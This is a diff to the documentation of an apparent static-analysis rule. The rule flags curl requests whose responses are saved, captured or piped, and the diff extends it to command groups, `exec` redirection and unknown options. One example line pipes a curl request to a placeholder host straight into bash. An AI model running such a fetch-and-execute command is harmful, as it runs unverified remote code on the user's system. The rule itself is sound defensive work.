@@ -6,7 +6,10 @@ including requests implied by `--data`, `--form` or `--upload-file`. A GET
 still counts as a download, including `curl -G -d key=value URL`.
 
 The rule still checks responses written with `-o`, `-O` or shell redirection,
-captured by command substitution, or piped to another command. For example,
+captured by command substitution, or piped to another command. This includes
+a pipeline around a command group and output redirected earlier by `exec >file`.
+Unknown options can change where a response goes, so the rule keeps checking
+the request when it cannot establish the option roles. For example,
 `curl -X POST https://example.invalid/build | bash` runs the response.
 
 ## Why and when
